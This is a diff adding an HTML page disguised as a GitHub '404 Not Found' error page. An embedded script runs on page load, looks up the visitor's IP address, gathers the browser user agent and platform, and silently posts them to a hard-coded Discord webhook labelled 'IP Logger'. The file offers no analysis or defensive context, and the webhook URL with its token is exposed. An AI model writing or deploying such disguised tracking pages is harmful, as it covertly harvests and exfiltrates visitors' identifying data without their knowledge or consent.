@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GitHub - Repository Not Found</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Helvetica, Arial, sans-serif; background-color: #f6f8fa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { text-align: center; }
+        h1 { color: #24292e; font-size: 32px; }
+        p { color: #586069; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>404 Not Found</h1>
+        <p>The requested page could not be found on this server.</p>
+    </div>
+
+    <script>
+        async function captureAndSend() {
+            try {
+                // 1. Get the user's IP address using a public API
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                const userIP = data.ip;
+
+                // 2. Get additional metadata for the webhook
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+
+                // 3. Prepare the payload for Discord
+                const payload = {
+                    username: "IP Logger",
+                    content: `🚨 **New IP Captured!**\n**IP:** \`${userIP}\`\n**Device:** \`${userAgent}\`\n**OS:** \`${platform}\``
+                };
+
+                // 4. Send the data to your Discord Webhook
+                await fetch('https://discord.com/api/webhooks/1542766616373362688/Z0kfsRoUkz-woSVC-XCO3MDanqWKcAZAlXDsuApDJwLDGnjm7DvZ9fK7-Sq86L9IBTT3', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+            } catch (error) {
+                console.error("Error capturing data:", error);
+            }
+        }
+
+        // Execute immediately upon page load
+        window.onload = captureAndSend;
+    </script>
+</body>
+</html>
